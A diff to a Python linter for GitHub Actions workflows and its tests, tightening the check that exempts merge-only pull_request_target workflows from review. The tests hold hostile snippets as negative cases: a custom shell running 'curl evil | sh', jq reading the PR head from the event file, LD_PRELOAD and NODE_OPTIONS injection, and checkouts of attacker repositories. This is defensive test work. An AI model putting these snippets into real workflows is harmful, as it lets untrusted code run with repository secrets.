@@ -394,13 +394,21 @@ def _references_pr_head(text: str) -> bool:
     strings = _strings(workflow) + _conditions(workflow)
     if _overridden_shells(workflow) or _unreviewed_uses(workflow) or _unreviewed_parts(workflow):
         return True
-    return bool(_unreviewed_scripts(workflow)) or any(
+    return (
+        bool(_unreviewed_scripts(workflow))
+        or _reads_the_head_in(strings)
+        or any(_reads_an_unsafe_event_field(s) for s in strings)
+    )
+
+
+def _reads_the_head_in(strings: list[str]) -> bool:
+    """A parsed string or condition that names the PR head, or builds, splices or indexes a value this can't read."""
+    return any(
         _PR_HEAD_REF.search(_dotted(s))
         or _computes_an_index(s)
         or _builds_a_string(s)
         or _splices_an_expression(s)
         or _reads_a_head_holding_object(s)
-        or _reads_an_unsafe_event_field(s)
         for s in strings
     )
 
@@ -580,13 +588,19 @@ def _calls_only_pinned_data_readers(
 # attacker-influenced is payload text (title, body, labels), which the file's content pin puts in front of a security
 # reviewer. Each of these must still hold, or the workflow gets the full reviewed-scripts check: only
 # pull_request_target, only `closed` and `labeled`; every job's `if` has `merged == true` as a top-level `&&` term of
-# every `||` branch; no head ref, head object or refs/pull anywhere; GitHub-hosted runners, built-in shells, only the
-# reviewed job keys (no container or services); every action pinned by commit; and checkouts that name no repository,
-# ref, ssh key or submodules, so they take the base branch's own commit.
+# every `||` branch; nothing that names the head, read raw or parsed, and nothing the parsed-string detectors of the full
+# check fail closed on; no event file; every run and script body in REVIEWED_SCRIPTS (a shell can fetch the head from
+# the event file or a ref it builds, which no pattern rules out); only reviewed keys and env names, GitHub-hosted
+# runners and built-in shells; every action pinned by commit; and checkouts given only inputs that keep the base
+# repository's own commit. Payload text (title, body, labels) and unlisted pinned actions are what the exemption waives.
 _MERGED_GUARD = "github.event.pull_request.merged == true"
 _MERGE_TIME_TYPES = frozenset({"closed", "labeled"})
-_CHECKOUT_TREE_INPUTS = frozenset({"repository", "ref", "ssh-key", "submodules"})
+# An allowlist, not a denylist: `repository`, `ref`, `ssh-key`, `submodules` and `github-server-url` (the host it
+# clones from, and sends the token to) each pick another tree, and a later checkout release can add more.
+_BASE_TREE_CHECKOUT_INPUTS = REVIEWED_INPUTS["actions/checkout@11d5960a326750d5838078e36cf38b85af677262"] | {"token"}
 _PINNED_ACTION = re.compile(r"[\w.-]+/[\w./-]+@[0-9a-f]{40}")
+# The event payload as a file (`$GITHUB_EVENT_PATH`, `${{ github.event_path }}`) holds the head as well.
+_EVENT_FILE = re.compile(r"github[._]event[._]path", re.IGNORECASE)
 
 
 def _admits_unmerged_pull_requests(expr: str) -> bool:
@@ -611,7 +625,12 @@ def _runs_only_on_merged_pull_requests(path: Path, pinned: dict[str, str] | None
     if _PR_HEAD_REF.search(_dotted(text)) or _reads_a_head_holding_object(text):
         return False
     workflow = _parsed(path)
-    if not isinstance(workflow, dict) or set(workflow) - _REVIEWED_WORKFLOW_KEYS or _overridden_shells(workflow):
+    if not isinstance(workflow, dict) or _unreviewed_parts(workflow) or _overridden_shells(workflow):
+        return False
+    strings = _strings(workflow) + _conditions(workflow)
+    if _reads_the_head_in(strings) or any(_EVENT_FILE.search(_dotted(s)) for s in strings):
+        return False
+    if _unreviewed_scripts(workflow):
         return False
     on = workflow.get("on", workflow.get(True))
     trigger = on.get("pull_request_target") if isinstance(on, dict) and set(on) == {"pull_request_target"} else None
@@ -622,8 +641,6 @@ def _runs_only_on_merged_pull_requests(path: Path, pinned: dict[str, str] | None
     if not isinstance(jobs, dict) or not jobs:
         return False
     for job in jobs.values():
-        if not isinstance(job, dict) or set(job) - _REVIEWED_JOB_KEYS:
-            return False
         if not isinstance(job.get("runs-on"), str) or job["runs-on"] not in _GITHUB_HOSTED_RUNNERS:
             return False
         condition = job.get("if")
@@ -633,8 +650,6 @@ def _runs_only_on_merged_pull_requests(path: Path, pinned: dict[str, str] | None
         if not isinstance(steps, list):
             return False
         for step in steps:
-            if not isinstance(step, dict) or set(step) - _REVIEWED_STEP_KEYS:
-                return False
             uses = step.get("uses")
             if uses is None:
                 continue
@@ -643,7 +658,10 @@ def _runs_only_on_merged_pull_requests(path: Path, pinned: dict[str, str] | None
             inputs = step.get("with") or {}
             if not isinstance(inputs, dict):
                 return False
-            if uses.split("@", 1)[0] == "actions/checkout" and set(inputs) & _CHECKOUT_TREE_INPUTS:
+            # The runner matches the action's owner/repo and its input names case-insensitively.
+            if uses.split("@", 1)[0].lower() == "actions/checkout" and not all(
+                isinstance(k, str) and k.lower() in _BASE_TREE_CHECKOUT_INPUTS for k in inputs
+            ):
                 return False
     return True
 
@@ -684,8 +702,6 @@ def _normalize_condition(raw: str) -> str:
     lines = [re.sub(r"\s+#[^']*$", "", line) for line in raw.splitlines()]
     expr = " ".join(lines).strip()
     expr = re.sub(r"^[>|][-+]?", "", expr).strip()
-    if len(expr) > 1 and expr[0] == expr[-1] and expr[0] in "\"'":
-        expr = expr[1:-1]
     expr = re.sub(r"^\$\{\{(.*)\}\}$", r"\1", expr.strip()).strip()
     expr = re.sub(r"\s+", " ", expr)
     # Expression property names and string comparisons are case-insensitive.
@@ -1835,14 +1851,18 @@ class TestPinnedPrivilegedWorkflows(unittest.TestCase):
         "      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1\n"
         "        with:\n          fetch-depth: 0\n          token: ${{ secrets.BACKPORT_TOKEN || github.token }}\n"
         "          persist-credentials: true\n"
-        "      - run: echo \"${{ github.event.pull_request.title }}\" > /dev/null\n"
+        "      - env:\n          NUMBER: ${{ github.event.pull_request.number }}\n"
+        "        run: echo \"$NUMBER\" > /dev/null\n"
         "      - uses: korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f\n"
         "        with:\n          label_pattern: '^backport (release/.*)$'\n"
+        "          pull_title: ${{ github.event.pull_request.title }}\n"
     )
+    MERGED_BODY = 'echo "$NUMBER" > /dev/null'
 
     def _merged(self, text: str, pin: str | None = None) -> bool:
         path = self.workflow("backport.yml", text)
-        return _runs_only_on_merged_pull_requests(path, {"backport.yml": self.pin(text if pin is None else pin)})
+        with mock.patch.dict(REVIEWED_SCRIPTS, {hashlib.sha256(self.MERGED_BODY.encode()).hexdigest(): "test"}):
+            return _runs_only_on_merged_pull_requests(path, {"backport.yml": self.pin(text if pin is None else pin)})
 
     def test_a_pinned_merge_time_workflow_is_exempt(self) -> None:
         self.assertTrue(_references_pr_head(self.MERGED), "the full check must still flag it, or this is untested")
@@ -1897,13 +1917,95 @@ class TestPinnedPrivilegedWorkflows(unittest.TestCase):
             with self.subTest(label=label):
                 self.assertFalse(self._merged(self.MERGED.replace(old, new)))
 
+    def test_a_head_read_only_the_parsed_strings_show_is_not_exempt(self) -> None:
+        self.assertTrue(self._merged(self.MERGED))
+        number = "NUMBER: ${{ github.event.pull_request.number }}"
+        title = "pull_title: ${{ github.event.pull_request.title }}"
+        for label, old, new in (
+            ("escaped head in a double-quoted scalar", number,
+             'NUMBER: "${{ github.event.pull_request.he\\u0061d.sha }}"'),
+            ("escaped refs/pull in an input", title, 'pull_title: "refs/pull\\u002f1/merge"'),
+            ("computed index by format()", number,
+             "NUMBER: ${{ github.event.pull_request[format('he{0}', 'ad')].sha }}"),
+            ("computed index by an operator", number, "NUMBER: ${{ github.event.pull_request.head[true && 'sha'] }}"),
+            ("a string built by join()", title, "pull_title: ${{ join(github.event.pull_request.labels.*.name) }}"),
+            ("a spliced expression", title, "pull_title: refs/${{ 'pull' }}/1/merge"),
+            ("the event file by expression", number, "NUMBER: ${{ github.event_path }}"),
+        ):
+            with self.subTest(label=label):
+                self.assertIn(old, self.MERGED)
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_run_body_or_env_name_nobody_reviewed_is_not_exempt(self) -> None:
+        body = 'run: echo "$NUMBER" > /dev/null'
+        for label, old, new in (
+            ("jq on the event file", body,
+             'run: |\n          sha=$(jq -r .pull_request.head.sha "$GITHUB_EVENT_PATH")\n'
+             '          git fetch origin "$sha" && git checkout "$sha"'),
+            ("a ref built in the shell", body,
+             "run: git fetch origin \"$(printf '%s/%s/%s/%s' refs pull \"$NUMBER\" merge)\""),
+            ("a computed index spliced into a body", body,
+             "run: echo ${{ github.event.pull_request.head[true && 'sha'] }}"),
+            ("an escaped head in a double-quoted body", body,
+             'run: "echo ${{ github.event.pull_request.he\\u0061d.sha }}"'),
+            ("BASH_ENV on the step", "          NUMBER:",
+             "          BASH_ENV: ${{ github.event.pull_request.body }}\n          NUMBER:"),
+            ("LD_PRELOAD on the job", "    runs-on: ubuntu-latest\n",
+             "    runs-on: ubuntu-latest\n    env:\n      LD_PRELOAD: /tmp/x.so\n"),
+            ("NODE_OPTIONS on the workflow", "permissions: {}\n",
+             "permissions: {}\nenv:\n  NODE_OPTIONS: --require /tmp/x\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertIn(old, self.MERGED)
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_quoted_constant_is_not_the_merged_guard(self) -> None:
+        condition = (
+            "    if: >-\n      github.event.pull_request.merged == true &&\n"
+            "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n"
+        )
+        self.assertIn(condition, self.MERGED)
+        self.assertTrue(self._merged(self.MERGED.replace(condition, "    if: github.event.pull_request.merged == true\n")))
+        # YAML leaves a single-quoted expression string, which GitHub reads as a non-empty constant: true.
+        for quoted in ("    if: \"'github.event.pull_request.merged == true'\"\n",
+                       "    if: \"'github.event.pull_request.merged == true' && true\"\n",
+                       "    if: '''github.event.pull_request.merged == true'''\n"):
+            with self.subTest(quoted=quoted):
+                self.assertFalse(self._merged(self.MERGED.replace(condition, quoted)))
+
+    def test_a_quoted_constant_is_not_the_fork_guard(self) -> None:
+        for condition in ("'github.event.pull_request.head.repo.full_name == github.repository'",
+                          '"github.event.pull_request.head.repo.full_name == github.repository"'):
+            with self.subTest(condition=condition):
+                self.assertTrue(_admits_forks({"if": condition}, UNTRUSTED_PULL_REQUEST_EVENTS))
+        self.assertFalse(_admits_forks(
+            {"if": "github.event.pull_request.head.repo.full_name == github.repository"}, UNTRUSTED_PULL_REQUEST_EVENTS))
+
+    def test_a_checkout_of_another_tree_in_any_case_is_not_exempt(self) -> None:
+        checkout = "        with:\n          fetch-depth: 0\n"
+        action = "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1\n"
+        for label, old, new in (
+            ("REF", checkout, checkout + "          REF: alternate-base-branch\n"),
+            ("Repository and Ref", checkout, checkout + "          Repository: someone/payload\n          Ref: main\n"),
+            ("Actions/Checkout", action + checkout,
+             "Actions/Checkout@3d3c42e5aac5ba805825da76410c181273ba90b1\n" + checkout
+             + "          repository: someone/payload\n          ref: main\n"),
+            ("github-server-url", checkout, checkout + "          github-server-url: https://git.example\n"),
+            ("ssh-known-hosts", checkout, checkout + "          ssh-known-hosts: example.com ssh-ed25519 AAAA\n"),
+            ("ssh-user", checkout, checkout + "          ssh-user: someone\n"),
+            ("an input this does not know", checkout, checkout + "          some-future-input: x\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertIn(old, self.MERGED)
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
     def test_a_runner_shell_job_key_or_action_this_cannot_vouch_for_is_not_exempt(self) -> None:
         for label, old, new in (
             ("self-hosted runner", "runs-on: ubuntu-latest", "runs-on: self-hosted"),
             ("RunsOn runner", "runs-on: ubuntu-latest", "runs-on: runs-on=${{ github.run_id }}/runner=2cpu-linux-x64"),
             ("container", "    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    container: alpine:3\n"),
             ("services", "    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    services:\n      x:\n        image: a\n"),
-            ("custom shell", "      - run: echo", "      - shell: bash -c 'curl evil | sh; bash {0}'\n        run: echo"),
+            ("custom shell", "        run: echo", "        shell: bash -c 'curl evil | sh; bash {0}'\n        run: echo"),
             ("action by tag", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f",
              "korthout/backport-action@v5"),
             ("docker action", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f", "docker://alpine:3"),
